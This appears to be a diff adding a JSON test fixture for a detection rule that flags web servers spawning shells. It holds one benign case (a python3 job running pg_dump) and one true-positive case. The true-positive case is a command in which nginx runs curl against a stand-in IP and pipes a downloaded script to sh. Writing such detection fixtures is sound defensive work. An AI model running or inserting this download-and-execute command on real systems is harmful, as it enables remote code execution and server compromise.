@@ -1,0 +1,24 @@
+[
+  {
+    "case": "true_positive",
+    "description": "nginx spawning /bin/sh to download and execute payload",
+    "events": [
+      {
+        "ParentImage": "/usr/sbin/nginx",
+        "Image": "/bin/sh",
+        "CommandLine": "/bin/sh -c \"curl -s http://198.51.100.23/x.sh | sh\""
+      }
+    ]
+  },
+  {
+    "case": "benign_false_positive",
+    "description": "Scheduled python3 batch job running bash backup (not a web server parent)",
+    "events": [
+      {
+        "ParentImage": "/usr/bin/python3",
+        "Image": "/bin/bash",
+        "CommandLine": "/bin/bash -c \"pg_dump ledger_db\""
+      }
+    ]
+  }
+]
